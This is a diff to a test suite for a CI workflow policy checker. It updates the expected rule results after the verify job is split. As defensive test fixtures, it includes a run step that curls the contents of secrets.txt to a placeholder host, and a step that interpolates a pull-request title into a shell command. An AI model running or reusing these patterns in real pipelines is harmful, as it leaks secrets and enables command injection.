@@ -5,7 +5,7 @@
  * - "Deploy jobs cannot run on a PR": each deploy job's `if:` is a plain
  *   conjunction that is false for every pull_request context (the run logs
  *   on GitHub show the jobs skipped; see docs/ops/ci.md).
- * - "A PR runs verify and fails on a failing test": verify is unconditional,
+ * - "A PR runs verify and fails on a failing test": verify always checks both prerequisites,
  *   runs on pull_request and runs the unit tests with no continue-on-error.
  */
 import { readFileSync } from 'node:fs';
@@ -40,7 +40,7 @@ describe('the real workflows', () => {
 
   it('grep: only the deploy jobs mention the Cloudflare secret, and both do', () => {
     const jobs = readJobs(readLines(CI));
-    expect(jobs.map((j) => j.name)).toEqual(['verify', 'mutation', 'build', 'e2e', 'e2e-fake-serial-shard', 'e2e-fake-serial', 'attest', 'deploy-staging', 'deploy-production']);
+    expect(jobs.map((j) => j.name)).toEqual(['verify-static', 'verify-unit', 'verify', 'mutation', 'build', 'e2e', 'e2e-fake-serial-shard', 'e2e-fake-serial', 'attest', 'deploy-staging', 'deploy-production']);
     const mentioning = jobs.filter((j) => j.lines.some((l) => l.text.includes(DEPLOY_SECRET) || /\bsecrets\b/.test(l.text))).map((j) => j.name);
     expect(mentioning).toEqual([...DEPLOY_JOBS]);
     // Nothing outside the jobs block mentions it either (comments aside).
@@ -74,7 +74,7 @@ describe('the real workflows', () => {
 describe('secrets', () => {
   it('fails when the verify job references the Cloudflare secret', () => {
     const bad = mutate(CI, '      - name: Typecheck\n', '      - name: Typecheck\n        env:\n          T: ${{ secrets.CLOUDFLARE_API_TOKEN }}\n');
-    expect(rules(bad)).toEqual(['secret-outside-deploy']);
+    expect(rules(bad)).toEqual(['secret-outside-deploy', 'verify-job']);
   });
 
   it('fails when the build job names the token even without secrets.', () => {
@@ -94,7 +94,7 @@ describe('secrets', () => {
 
   it('fails when a secret hides in a run script of another job', () => {
     const bad = mutate(CI, '        run: pnpm lint\n', '        run: |\n          echo "${SECRETS}" && curl -H "x: $(cat secrets.txt)" x\n');
-    expect(rules(bad)).toEqual(['secret-outside-deploy']);
+    expect(rules(bad)).toEqual(['secret-outside-deploy', 'verify-job']);
   });
 
   // Verifier finding: a job the line reader did not recognise was folded into
@@ -176,32 +176,32 @@ describe('bundle scan targets (P1-00)', () => {
   });
 
   it('a scan in any other job fails', () => {
-    expect(rules(mutate(CI, '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: node tools/gates/src/bundle/cli.ts --target staging apps/web/dist\n'))).toEqual(['bundle-scan-target']);
+    expect(rules(mutate(CI, '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: node tools/gates/src/bundle/cli.ts --target staging apps/web/dist\n'))).toEqual(['verify-job', 'bundle-scan-target']);
   });
 });
 
 describe('the localhost bench build never appears in a workflow (P1-00)', () => {
   it.each([
-    ['a bench build in verify', '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: pnpm build:bench\n'],
+    ['a bench build in verify', '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: pnpm build:bench\n'],
     ['a bench vite build in the build job', '        run: pnpm --filter @synthetos/web build\n', '        run: pnpm --filter @synthetos/web exec vite build --mode bench\n'],
     ['packaging dist-bench', '            -cf artifact/run-web.tar -C a/apps/web/dist .\n', '            -cf artifact/run-web.tar -C a/apps/web/dist-bench .\n'],
-    ['serving it', '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: node tools/gates/src/bench/cli.ts\n'],
-    ['the bench Playwright suite (root script)', '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: pnpm e2e:bench\n'],
-    ['the bench Playwright suite (e2e package)', '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: pnpm --filter @synthetos/e2e e2e:bench\n'],
-    ['the bench Playwright config', '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: pnpm --filter @synthetos/e2e exec playwright test -c playwright.bench.config.ts\n'],
-    ['vite -m bench', '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: pnpm --filter @synthetos/web exec vite build -m bench\n'],
-    ['--mode with two spaces', '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: pnpm --filter @synthetos/web exec vite build --mode  bench\n'],
-    ['a quoted --target', '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: node tools/gates/src/bundle/cli.ts --target "bench" x\n'],
-    ['the root check script, which builds the bench artifact', '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: pnpm check\n'],
-    ['the root check script through run', '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: pnpm run check\n'],
+    ['serving it', '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: node tools/gates/src/bench/cli.ts\n'],
+    ['the bench Playwright suite (root script)', '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: pnpm e2e:bench\n'],
+    ['the bench Playwright suite (e2e package)', '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: pnpm --filter @synthetos/e2e e2e:bench\n'],
+    ['the bench Playwright config', '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: pnpm --filter @synthetos/e2e exec playwright test -c playwright.bench.config.ts\n'],
+    ['vite -m bench', '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: pnpm --filter @synthetos/web exec vite build -m bench\n'],
+    ['--mode with two spaces', '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: pnpm --filter @synthetos/web exec vite build --mode  bench\n'],
+    ['a quoted --target', '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: node tools/gates/src/bundle/cli.ts --target "bench" x\n'],
+    ['the root check script, which builds the bench artifact', '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: pnpm check\n'],
+    ['the root check script through run', '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: pnpm run check\n'],
   ])('%s fails', (_name, from, to) => {
     expect(rules(mutate(CI, from, to))).toContain('bench-never-in-ci');
   });
 
   it('does not trip on the committed workflow or on near names (ci-policy, another check: script)', () => {
     expect(rules(CI)).not.toContain('bench-never-in-ci');
-    expect(rules(mutate(CI, '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: pnpm ci-policy\n'))).not.toContain('bench-never-in-ci');
-    expect(rules(mutate(CI, '        run: pnpm -r test\n', '        run: pnpm -r test\n      - run: pnpm check:licences\n'))).not.toContain('bench-never-in-ci');
+    expect(rules(mutate(CI, '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: pnpm ci-policy\n'))).not.toContain('bench-never-in-ci');
+    expect(rules(mutate(CI, '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n      - run: pnpm check:licences\n'))).not.toContain('bench-never-in-ci');
   });
 
   it('applies to every workflow file, not only ci.yml', () => {
@@ -216,7 +216,7 @@ describe('verify', () => {
   });
 
   it('fails when verify stops running the tests', () => {
-    expect(rules(mutate(CI, '        run: pnpm -r test\n', '        run: echo skipped\n'))).toEqual(['verify-job']);
+    expect(rules(mutate(CI, "workspace) pnpm -r --filter '!synthetos-run' --filter '!@synthetos/gates' test ;;", '        run: echo skipped\n'))).toEqual(['verify-job']);
   });
 
   it('fails when CI no longer runs on pull requests', () => {
@@ -224,7 +224,7 @@ describe('verify', () => {
   });
 
   it('fails on continue-on-error anywhere', () => {
-    expect(rules(mutate(CI, '        run: pnpm -r test\n', '        run: pnpm -r test\n        continue-on-error: true\n'))).toEqual(['continue-on-error']);
+    expect(rules(mutate(CI, '        run: pnpm ci-policy\n', '        run: pnpm ci-policy\n        continue-on-error: true\n'))).toEqual(['continue-on-error', 'verify-job']);
   });
 });
 
@@ -370,8 +370,8 @@ describe('undo a failed deployment (P0 review)', () => {
 
 describe('supply chain and injection', () => {
   it('fails on an action pinned by tag', () => {
-    expect(rules(mutate(CI, 'actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1', 'actions/checkout@v7'))).toEqual(['unpinned-action']);
-    expect(rules(mutate(CI, 'actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1', 'actions/checkout@3d3c42e'))).toEqual(['unpinned-action']);
+    expect(rules(mutate(CI, 'actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1', 'actions/checkout@v7'))).toEqual(['unpinned-action', 'verify-job']);
+    expect(rules(mutate(CI, 'actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1', 'actions/checkout@3d3c42e'))).toEqual(['unpinned-action', 'verify-job']);
   });
 
   it('fails on pull_request_target and workflow_run', () => {
@@ -380,7 +380,7 @@ describe('supply chain and injection', () => {
   });
 
   it('fails on ${{ }} inside a run script, single-line or block', () => {
-    expect(rules(mutate(CI, '        run: pnpm lint\n', '        run: echo "${{ github.event.pull_request.title }}"\n'))).toEqual(['expression-in-run']);
+    expect(rules(mutate(CI, '        run: pnpm lint\n', '        run: echo "${{ github.event.pull_request.title }}"\n'))).toEqual(['expression-in-run', 'verify-job']);
     expect(rules(mutate(CI, '          mkdir -p artifact\n', '          mkdir -p artifact-${{ github.head_ref }}\n'))).toEqual(['expression-in-run']);
   });
 
